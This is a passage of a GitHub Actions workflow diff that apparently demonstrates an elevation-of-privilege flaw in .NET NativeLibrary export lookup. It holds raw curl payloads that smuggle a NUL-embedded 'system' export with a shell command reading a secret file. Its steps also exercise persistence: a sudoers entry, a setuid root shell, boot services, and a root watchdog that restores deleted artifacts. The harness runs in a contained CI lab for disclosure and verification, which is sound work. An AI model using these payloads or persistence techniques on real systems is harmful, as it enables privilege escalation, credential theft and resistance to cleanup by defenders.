+            sudo -n bash -c "DOTNET_CLI_HOME=/tmp/eop549-cli-home setsid nohup /opt/eop549/dotnet${tag}/dotnet /opt/eop549/apps/host${tag}/Host.dll --port ${port} --guard ${guard} --api ${api} --bind 0.0.0.0 --log /opt/eop549/logs/${name}.log $* > /opt/eop549/logs/${name}.stdout 2>&1 < /dev/null &"
+          }
+          ports=""
+          for tag in $TAGS; do
+            case $tag in
+              8) b=5600 ;; 9) b=5610 ;; 10) b=5620 ;; 11) b=5630 ;; 12) b=5640 ;;
+            esac
+            start_host "$tag" "$b"       exact    getexport    "host${tag}-get"
+            start_host "$tag" "$((b+1))" exact    trygetexport "host${tag}-try"
+            start_host "$tag" "$((b+2))" hardened getexport    "host${tag}-hard"
+            ports="$ports $b $((b+1)) $((b+2))"
+            if [ "$tag" = "10" ] || [ "$tag" = "12" ]; then
+              start_host "$tag" "$((b+3))" escape      getexport "host${tag}-escape"
+              start_host "$tag" "$((b+4))" trimnul     getexport "host${tag}-trimnul"
+              start_host "$tag" "$((b+5))" plugin      getexport "host${tag}-plugin"
+              start_host "$tag" "$((b+6))" length      getexport "host${tag}-length"
+              start_host "$tag" "$((b+7))" prefixguard getexport "host${tag}-prefixguard"
+              start_host "$tag" "$((b+8))" plugin      getexport "host${tag}-compose" --suffix .plugin
+              start_host "$tag" "$((b+9))" exact       getexport "host${tag}-prefixcompose" --prefix eop549_
+              ports="$ports $((b+3)) $((b+4)) $((b+5)) $((b+6)) $((b+7)) $((b+8)) $((b+9))"
+            fi
+          done
+          for p in $ports; do
+            ok=0
+            for i in $(seq 1 120); do
+              if (exec 3<>/dev/tcp/127.0.0.1/$p) 2>/dev/null; then exec 3<&-; exec 3>&-; ok=1; break; fi
+              sleep 0.5
+            done
+            echo "PORT $p listening=$ok"
+            test "$ok" = 1
+          done
+          sleep 1
+          echo '--- host process identities (must be root) ---'
+          pgrep -af '/opt/eop549/apps/host' || true
+          for f in /opt/eop549/logs/host*.log; do echo "== $f"; head -1 "$f"; done
+
+      - name: Run low-privilege callers through every runtime train
+        shell: bash
+        run: |
+          set -uo pipefail
+          tags_arr=($TAGS)
+          last=${tags_arr[${#tags_arr[@]}-1]}
+          for tag in $TAGS; do
+            case $tag in
+              8) b=5600 ;; 9) b=5610 ;; 10) b=5620 ;; 11) b=5630 ;; 12) b=5640 ;;
+            esac
+            extra=""
+            if [ "$tag" = "10" ] || [ "$tag" = "12" ]; then
+              extra="--port-escape-get $((b+3)) --port-trimnul-get $((b+4)) --port-plugin-get $((b+5)) --port-length-get $((b+6)) --port-prefixguard-get $((b+7)) --port-compose-get $((b+8)) --port-prefixcompose-get $((b+9))"
+            fi
+            if [ "$tag" = "10" ]; then extra="$extra --shapes true"; fi
+            if [ "$tag" = "$last" ]; then persist=full; else persist=none; fi
+            sudo -u eop549caller -n env HOME=/home/eop549caller /opt/eop549/dotnet$tag/dotnet /opt/eop549/apps/client$tag/Client.dll --label linux-net$tag --rounds 20 --port-exact-get $b --port-hardened-get $((b+1)) --port-exact-try $((b+2)) $extra --persist $persist --vault /opt/eop549/vault --secret /opt/eop549/vault/secret.txt --public /opt/eop549/public > /opt/eop549/public/client-net$tag.out 2> /opt/eop549/public/client-net$tag.err
+            echo "CLIENT net$tag EXIT=$?"
+            cat /opt/eop549/public/client-net$tag.out
+            cat /opt/eop549/public/client-net$tag.err >&2 || true
+          done
+
+      - name: Run raw HTTP caller (curl, no custom client)
+        shell: bash
+        run: |
+          set -uo pipefail
+          sudo -u eop549caller -n curl -s -X POST 'http://127.0.0.1:5620/invoke' -H 'Content-Type: application/json' --data '{"op":"resolve_invoke","export":"system\u0000Allowed","arg":"echo SYNTH-EOP549-R3-RAWX > /opt/eop549/vault/probe-raw.txt && cat /opt/eop549/vault/secret.txt > /opt/eop549/public/leak-raw.txt"}' > /opt/eop549/public/raw-linux.out 2> /opt/eop549/public/raw-linux.err
+          echo "RAW_HTTP_EXIT=$?"
+          cat /opt/eop549/public/raw-linux.out
+          cat /opt/eop549/public/raw-linux.err >&2 || true
+
+      - name: Admin verification of arms and installed persistence
+        shell: bash
+        run: |
+          set -euo pipefail
+          sudo -n python3 eop-l549-r3/verify_linux.py --phase post --tags "$(echo $TAGS | tr ' ' ',')" | tee /opt/eop549/public/admin-post.json
+
+      - name: Remove initial hosts, then prove the boot-registered root host, boot proof and netns caller
+        shell: bash
+        run: |
+          set -uo pipefail
+          # Stop only the initial per-runtime hosts, leaving the boot-registered root host on 5530.
+          pids=$(pgrep -af '/opt/eop549/apps/host' | grep -v -- '--port 5530' | awk '{print $1}')
+          if [ -n "$pids" ]; then sudo -n kill $pids || true; fi
+          sleep 2
+          echo "INITIAL_HOSTS_LEFT=$(pgrep -af '/opt/eop549/apps/host' | grep -vc -- '--port 5530' || true)"
+          ok=0
+          for i in $(seq 1 120); do
+            if (exec 3<>/dev/tcp/127.0.0.1/5530) 2>/dev/null; then exec 3<&-; exec 3>&-; ok=1; break; fi
+            sleep 0.5
+          done
+          echo "BOOT_HOST_LISTENING_5530=$ok"
+          test "$ok" = 1
+          sudo -n systemctl start eop549r3-bootproof.service || true
+          sleep 2
+          cat /opt/eop549/vault/bootproof.txt 2>/dev/null || echo NO_BOOTPROOF_YET
+          sudo -u eop549caller -n env HOME=/home/eop549caller /opt/eop549/dotnet10/dotnet /opt/eop549/apps/client10/Client.dll --mode probe --label linux-bootprobe --host 127.0.0.1 --port-exact-get 5530 --vault /opt/eop549/vault --secret /opt/eop549/vault/secret.txt --public /opt/eop549/public > /opt/eop549/public/probe-linux-bootprobe.out 2> /opt/eop549/public/probe-linux-bootprobe.err
+          echo "BOOTPROBE_EXIT=$?"
+          cat /opt/eop549/public/probe-linux-bootprobe.out
+          set +e
+          sudo -n ip netns add eop549r3ns
+          sudo -n ip link add eop549r3h type veth peer name eop549r3n
+          sudo -n ip link set eop549r3n netns eop549r3ns
+          sudo -n ip addr add 10.211.0.1/24 dev eop549r3h
+          sudo -n ip link set eop549r3h up
+          sudo -n ip netns exec eop549r3ns ip addr add 10.211.0.2/24 dev eop549r3n
+          sudo -n ip netns exec eop549r3ns ip link set eop549r3n up
+          sudo -n ip netns exec eop549r3ns ip link set lo up
+          sudo -n ip netns exec eop549r3ns ip route add default via 10.211.0.1
+          sudo -n ip netns exec eop549r3ns sudo -u eop549caller -n env HOME=/home/eop549caller /opt/eop549/dotnet10/dotnet /opt/eop549/apps/client10/Client.dll --mode probe --label linux-netns --host 10.211.0.1 --port-exact-get 5530 --vault /opt/eop549/vault --secret /opt/eop549/vault/secret.txt --public /opt/eop549/public > /opt/eop549/public/probe-linux-netns.out 2> /opt/eop549/public/probe-linux-netns.err
+          echo "NETNS_PROBE_EXIT=$?"
+          cat /opt/eop549/public/probe-linux-netns.out 2>/dev/null
+          set -e
+          sudo -n python3 eop-l549-r3/verify_linux.py --phase persist --probes linux-bootprobe,linux-netns | tee /opt/eop549/public/persist-verify.json
+
+      - name: Snapshot initial evidence before remediation
+        shell: bash
+        run: |
+          set -euo pipefail
+          sudo -n mkdir -p /tmp/eop549r3-evidence/initial
+          sudo -n cp -a /opt/eop549/public/. /tmp/eop549r3-evidence/initial/
+          sudo -n cp -a /opt/eop549/logs/. /tmp/eop549r3-evidence/initial/
+          sudo -n chmod -R a+rX /tmp/eop549r3-evidence
+          echo "SNAPSHOT_INITIAL_FILES=$(find /tmp/eop549r3-evidence/initial -type f | wc -l)"
+
+      - name: Remediation resistance - delete visible artifacts and prove the root watchdog restores them
+        shell: bash
+        run: |
+          set -uo pipefail
+          t0=$(date +%s)
+          sudo -n systemctl disable --now eop549r3-boothost.service eop549r3-bootproof.service || true
+          sudo -n rm -f /etc/systemd/system/eop549r3-boothost.service /etc/systemd/system/eop549r3-bootproof.service /etc/sudoers.d/eop549r3 /usr/local/bin/eop549r3rootshell
+          sudo -n pkill -f '/opt/eop549/apps/host' || true
+          sudo -n rm -rf /opt/eop549
+          sudo -n systemctl daemon-reload || true
+          echo "AFTER_REMOVAL_ROOT_EXISTS=$(test -e /opt/eop549 && echo yes || echo no)"
+          echo "WATCHDOG_ACTIVE_AFTER_REMOVAL=$(sudo -n systemctl is-active eop549r3-watchdog.service || true)"
+          ok=0
+          for i in $(seq 1 90); do
+            if [ -f /opt/eop549/apps/host10/Host.dll ] && [ -f /etc/sudoers.d/eop549r3 ] && [ -x /usr/local/bin/eop549r3rootshell ] && (exec 3<>/dev/tcp/127.0.0.1/5530) 2>/dev/null; then exec 3<&-; exec 3>&-; ok=1; break; fi
+            sleep 1
+          done
+          t1=$(date +%s)
+          echo "RESTORED_BY_WATCHDOG=$ok SECONDS_TO_RESTORE=$((t1-t0))"
+          test "$ok" = 1
+          sudo -u eop549caller -n curl -s -X POST 'http://127.0.0.1:5530/invoke' -H 'Content-Type: application/json' --data '{"op":"resolve_invoke","export":"system\u0000Allowed","arg":"echo SYNTH-EOP549-R3-RAWPOST > /opt/eop549/vault/probe-rawpost.txt && cat /opt/eop549/vault/secret.txt > /opt/eop549/public/leak-rawpost.txt"}' > /opt/eop549/public/raw-linux-post.out 2> /opt/eop549/public/raw-linux-post.err
+          echo "RAW_POST_EXIT=$?"
+          cat /opt/eop549/public/raw-linux-post.out
+          cat /opt/eop549/public/raw-linux-post.err >&2 || true
+          sudo -n python3 eop-l549-r3/verify_linux.py --phase remediation | tee /opt/eop549/public/remediation.json
+
+      - name: Snapshot post-remediation evidence
+        shell: bash
+        run: |
+          set -euo pipefail
+          sudo -n mkdir -p /tmp/eop549r3-evidence/post
+          sudo -n cp -a /opt/eop549/public/. /tmp/eop549r3-evidence/post/
+          sudo -n cp -a /opt/eop549/logs/. /tmp/eop549r3-evidence/post/
+          sudo -n chmod -R a+rX /tmp/eop549r3-evidence
+          echo "SNAPSHOT_POST_FILES=$(find /tmp/eop549r3-evidence/post -type f | wc -l)"
+
+      - name: Full remediation control - remove the watchdog and store, then prove no restoration
+        shell: bash
+        run: |
+          set -uo pipefail
+          sudo -n systemctl disable --now eop549r3-watchdog.service || true
+          sudo -n rm -f /etc/systemd/system/eop549r3-watchdog.service /etc/systemd/system/eop549r3-boothost.service /etc/systemd/system/eop549r3-bootproof.service /etc/sudoers.d/eop549r3 /usr/local/bin/eop549r3rootshell
+          sudo -n pkill -f '/opt/eop549/apps/host' || true
+          sudo -n rm -rf /opt/eop549 /var/lib/eop549r3
+          sudo -n systemctl daemon-reload || true
+          sleep 25
+          echo "FULLREMED_ROOT_EXISTS=$(test -e /opt/eop549 && echo yes || echo no)"
+          echo "FULLREMED_STORE_EXISTS=$(test -e /var/lib/eop549r3 && echo yes || echo no)"
+          sudo -n python3 eop-l549-r3/verify_linux.py --phase fullremed | tee /tmp/eop549r3-evidence/post/fullremed.json
+
+      - name: Upload evidence
+        if: always()
+        uses: actions/upload-artifact@v4
+        with:
+          name: eop-l376-r3-${{ matrix.runs-on }}
+          path: |
+            /tmp/eop549r3-evidence/**
+            /opt/eop549/public/*
+            /opt/eop549/logs/*.log
+          if-no-files-found: warn
+
+      - name: Cleanup
+        if: always()
+        shell: bash
+        run: |
+          sudo -n systemctl disable --now eop549r3-watchdog.service eop549r3-boothost.service eop549r3-bootproof.service 2>/dev/null || true
+          sudo -n pkill -f '/opt/eop549/apps/host' || true
+          sudo -n ip netns del eop549r3ns 2>/dev/null || true
+          sudo -n ip link del eop549r3h 2>/dev/null || true
+          sudo -n rm -f /etc/systemd/system/eop549r3-watchdog.service /etc/systemd/system/eop549r3-boothost.service /etc/systemd/system/eop549r3-bootproof.service /etc/sudoers.d/eop549r3 /usr/local/bin/eop549r3rootshell
+          sudo -n systemctl daemon-reload || true
+          sudo -n userdel -r eop549caller 2>/dev/null || true
+          sudo -n rm -rf /opt/eop549 /var/lib/eop549r3 /tmp/eop549r3-evidence
+          echo "TASKS_LEFT=$(pgrep -af '/opt/eop549/apps/host' | wc -l)"
+          echo "SUDOERS_LEFT=$(test -e /etc/sudoers.d/eop549r3 && echo yes || echo no)"
+          echo "SETUID_LEFT=$(test -e /usr/local/bin/eop549r3rootshell && echo yes || echo no)"
+          echo "UNITS_LEFT=$(test -e /etc/systemd/system/eop549r3-watchdog.service && echo yes || echo no)"
+          echo "USER_LEFT=$(id eop549caller 2>/dev/null && echo yes || echo no)"
+          echo "DIR_LEFT=$(test -d /opt/eop549 && echo yes || echo no)"
+          echo "STORE_LEFT=$(test -d /var/lib/eop549r3 && echo yes || echo no)"
+
+  fixed-bits:
+    name: EOP-L376 R3 fixed-bits source check
+    runs-on: ubuntu-latest
+    timeout-minutes: 20
+    steps:
+      - name: Checkout
+        uses: actions/checkout@v4
+        with:
+          persist-credentials: false
+
+      - name: Compare NativeLibrary.cs on main and every published release branch
+        shell: bash
+        run: |
+          set -euo pipefail
+          mkdir -p /tmp/nl && cd /tmp/nl
+          refs="main"
+          for r in release/12.0 release/11.0 release/10.0 release/9.0 release/8.0; do
+            if git ls-remote --exit-code https://github.com/dotnet/runtime "refs/heads/$r" >/dev/null 2>&1; then refs="$refs $r"; fi
+          done
+          echo "REFS_CHECKED=$refs"
+          for ref in $refs; do
+            f=$(echo "$ref" | tr '/' '_')
+            curl -sSf --retry 5 --retry-all-errors --retry-delay 2 -o "NativeLibrary-$f.cs" "https://raw.githubusercontent.com/dotnet/runtime/$ref/src/libraries/System.Private.CoreLib/src/System/Runtime/InteropServices/NativeLibrary.cs"
+            commit=$(git ls-remote https://github.com/dotnet/runtime "refs/heads/$ref" | cut -f1)
+            sha=$(sha256sum "NativeLibrary-$f.cs" | cut -d' ' -f1)
+            echo "REF=$ref COMMIT=$commit FILE_SHA256=$sha"
+          done
+          python3 - <<'PY'
+          import glob
+          import re
+          for path in sorted(glob.glob('/tmp/nl/NativeLibrary-*.cs')):
+              s = open(path, encoding='utf-8').read()
+              def body(sig):
+                  i = s.index(sig)
+                  j = s.index('{', i)
+                  depth = 0
+                  for k in range(j, len(s)):
+                      if s[k] == '{':
+                          depth += 1
+                      elif s[k] == '}':
+                          depth -= 1
+                          if depth == 0:
+                              return s[j:k]
+                  return ''
+              ge = body('public static IntPtr GetExport(IntPtr handle, string name)')
+              te = body('public static bool TryGetExport(IntPtr handle, string name, out IntPtr address)')
+              nul = "Contains('\\0')"
+              print("%s GetExport_NUL_check=%s TryGetExport_NUL_check=%s GetExport_only_null_checks=%s TryGetExport_only_null_checks=%s" % (
+                  path, nul in ge, nul in te,
+                  ('ArgumentException' not in ge) and ('GetSymbol' in ge),
+                  ('ArgumentException' not in te) and ('GetSymbol' in te)))
+              print("  GetExport_BODY=" + ' '.join(ge.split())[:240])
+              print("  TryGetExport_BODY=" + ' '.join(te.split())[:240])
+              methods = re.findall(r'public static [A-Za-z0-9_<>\[\], ?]+\s+([A-Za-z0-9_]+)\(([^)]*)\)', s)
+              print("  PUBLIC_STATIC_METHODS=" + '; '.join("%s(%s)" % (n, ' '.join(p.split())[:80]) for n, p in methods))
+              print("  GETSYMBOL_CALLERS=" + str(len(re.findall(r'GetSymbol\s*\(', s))))
+          PY
+          curl -sSf https://api.github.com/repos/dotnet/runtime/pulls/139378 -o /tmp/nl/pr139378.json || true
+          python3 - <<'PY'
+          import json
+          try:
+              d = json.load(open('/tmp/nl/pr139378.json'))
+              print("PR139378_STATE=%s MERGED=%s TITLE=%s" % (d.get('state'), d.get('merged'), d.get('title')))
+          except Exception as exc:
+              print("PR139378_LOOKUP_ERROR=" + str(exc))
+          PY
